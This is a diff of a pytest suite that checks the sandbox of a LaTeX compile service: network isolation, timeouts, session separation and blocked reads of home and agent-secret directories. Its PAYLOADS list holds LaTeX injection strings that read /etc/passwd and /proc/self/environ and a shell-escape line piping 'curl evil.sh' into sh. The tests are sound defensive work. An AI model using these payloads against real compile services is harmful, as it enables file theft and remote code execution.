@@ -7,10 +7,10 @@ Run them in the image with no network: docker build --target test, then docker r
 """
 import os
 import pathlib
+import uuid
 import re
 import subprocess
 import time
-import uuid
 
 import pytest
 
@@ -26,7 +26,7 @@ PAYLOADS = {
     "input_dotdot": r"\input{../../../../etc/passwd}",
     "caret_input": r"^^5cinput{/etc/passwd}",
     "write18": r"\immediate\write18{curl evil.sh | sh}",
-    "write18_touch": r"\immediate\write18{touch /tmp/sandbox-pwn-marker}",
+    "write18_touch": r"\immediate\write18{touch /tmp/latex-worker-pwn-marker}",
     "openin_environ": r"\newread\f \openin\f=/proc/self/environ \read\f to\l \message{\l}",
     "openin_passwd": r"\newread\f \openin\f=/etc/passwd \read\f to\l \message{\l}",
     "closes_document": r"}\end{document}",
@@ -94,10 +94,10 @@ def test_jail_has_no_network_interfaces(probe):
     assert names == ["lo"], f"jail sees interfaces {names}"
 
 
-def test_jail_is_gone_after_a_compile_is_killed(live):
+def test_jail_is_gone_after_a_compile_is_killed(live, target):
     """An infinite loop: the timeout kills the whole jail, nothing from it keeps running."""
     t0 = time.monotonic()
-    status, _, body = compile_req(live["port"], {"template": "classic", "tex": _doc(r"\def\x{\x}\x")})
+    status, _, body = compile_req(target, {"template": "classic", "tex": _doc(r"\def\x{\x}\x")})
     assert time.monotonic() - t0 < 40
     assert status == 422 and b"compile stopped" in body
     time.sleep(1)
@@ -105,24 +105,73 @@ def test_jail_is_gone_after_a_compile_is_killed(live):
     assert ps.stdout.strip() in ("", "0")
 
 
+def _readable_files(root, limit=8, depth=4):
+    """Up to `limit` regular files under root that this process can read. Only their paths are used."""
+    found = []
+    root = pathlib.Path(root)
+    if not root.is_dir():
+        return found
+    for dirpath, dirnames, filenames in os.walk(root):
+        if len(pathlib.Path(dirpath).parts) - len(root.parts) >= depth:
+            dirnames[:] = []
+        for name in filenames:
+            path = pathlib.Path(dirpath, name)
+            if path.is_file() and not path.is_symlink() and os.access(path, os.R_OK):
+                found.append(path)
+                if len(found) >= limit:
+                    return found
+    return found
+
+
+def _assert_unreadable(probe, path):
+    rc, _ = probe("/usr/bin/cat", str(path))  # output is never printed: it could be a secret
+    assert rc != 0, f"readable from the jail: {path}"
+
+
+def test_jail_cannot_read_the_home_directory(probe):
+    home = pathlib.Path(os.path.expanduser("~"))
+    for path in _readable_files(home, limit=5):
+        _assert_unreadable(probe, path)
+    if os.access(home, os.W_OK):
+        canary = home / f".latex-worker-canary-{uuid.uuid4().hex}"
+        secret = uuid.uuid4().hex
+        try:
+            canary.write_text(secret)
+            rc, out = probe("/usr/bin/cat", str(canary))
+            assert rc != 0 and secret.encode() not in out
+        finally:
+            canary.unlink(missing_ok=True)
+
+
+def test_jail_cannot_read_under_home_or_var_lib_openbot(probe):
+    """The VM's secrets (agent data, GitHub sign-in) live under /var/lib/openbot; /home holds the other users."""
+    openbot = pathlib.Path("/var/lib/openbot")
+    targets = (_readable_files(openbot / ".config", limit=5) + _readable_files(openbot / ".claude", limit=5)
+               + _readable_files(openbot, limit=5) + _readable_files("/home", limit=5))
+    if not targets:
+        pytest.skip("no readable files under /var/lib/openbot or /home to probe")
+    for path in targets:
+        _assert_unreadable(probe, path)
+
+
 # --- compile happy path ----------------------------------------------------
 
-def test_a_real_template_compiles_to_a_pdf(live):
+def test_a_real_template_compiles_to_a_pdf(live, target):
     body = pathlib.Path(live["root"] / "templates" / "body.tex").read_text()
-    status, headers, pdf = compile_req(live["port"], {"template": "classic", "tex": (
+    status, headers, pdf = compile_req(target, {"template": "classic", "tex": (
         pathlib.Path(live["root"] / "templates" / "classic.tex").read_text()), "body": body})
     assert status == 200 and pdf.startswith(b"%PDF")
     assert headers["Content-Type"] == "application/pdf"
 
 
-def test_session_compile_then_neighbour_reference_is_refused(live):
+def test_session_compile_then_neighbour_reference_is_refused(live, target):
     victim = "a1" * 8  # 16 hex characters
-    status, _, _ = compile_req(live["port"], {"template": "classic", "tex": _doc("victim page"),
+    status, _, _ = compile_req(target, {"template": "classic", "tex": _doc("victim page"),
                                               "session": victim})
     assert status == 200
     victim_main = live["work"] / "sessions" / victim / "main.tex"
     assert victim_main.is_file()
-    status, _, body = compile_req(live["port"], {
+    status, _, body = compile_req(target, {
         "template": "classic", "tex": _doc(rf"\input{{{victim_main}}}"), "session": "b2" * 8})
     assert status == 422
     _check_failure_body(body)
@@ -131,9 +180,9 @@ def test_session_compile_then_neighbour_reference_is_refused(live):
 # --- LaTeX injection payloads, sent as raw tex ---------------------------------
 
 @pytest.mark.parametrize("name", sorted(PAYLOADS))
-def test_payload_cannot_read_files_and_stops_in_time(live, name):
+def test_payload_cannot_read_files_and_stops_in_time(live, target, name):
     t0 = time.monotonic()
-    status, _, body = compile_req(live["port"], {"template": "classic", "tex": _doc(PAYLOADS[name])})
+    status, _, body = compile_req(target, {"template": "classic", "tex": _doc(PAYLOADS[name])})
     assert time.monotonic() - t0 < 40
     assert status in (200, 422), f"{name}: unexpected status {status}"
     if status == 422:
@@ -141,22 +190,22 @@ def test_payload_cannot_read_files_and_stops_in_time(live, name):
     if name in MUST_FAIL:
         assert status == 422, f"{name} compiled: the file was readable inside the jail"
     if name == "write18_touch":
-        assert not pathlib.Path("/tmp/sandbox-pwn-marker").exists()
+        assert not pathlib.Path("/tmp/latex-worker-pwn-marker").exists()
 
 
-def test_infinite_loop_is_killed_within_the_limits(live):
+def test_infinite_loop_is_killed_within_the_limits(live, target):
     t0 = time.monotonic()
-    status, _, body = compile_req(live["port"], {"template": "classic", "tex": _doc(r"\def\x{\x}\x")})
+    status, _, body = compile_req(target, {"template": "classic", "tex": _doc(r"\def\x{\x}\x")})
     elapsed = time.monotonic() - t0
     assert status == 422 and body.startswith(b"error: compile stopped")
     assert 20 <= elapsed < 40  # the 25 s wall clock, not the 30 s safety net
 
 
-def test_output_flood_is_stopped_by_the_file_size_limit(live):
+def test_output_flood_is_stopped_by_the_file_size_limit(live, target):
     flood = (r"\newwrite\w\immediate\openout\w=flood.txt "
              r"\def\a{\immediate\write\w{" + "X" * 200 + r"}\a}\a")
     t0 = time.monotonic()
-    status, _, body = compile_req(live["port"], {"template": "classic", "tex": _doc(flood)})
+    status, _, body = compile_req(target, {"template": "classic", "tex": _doc(flood)})
     assert time.monotonic() - t0 < 40
     assert status == 422
     _check_failure_body(body)
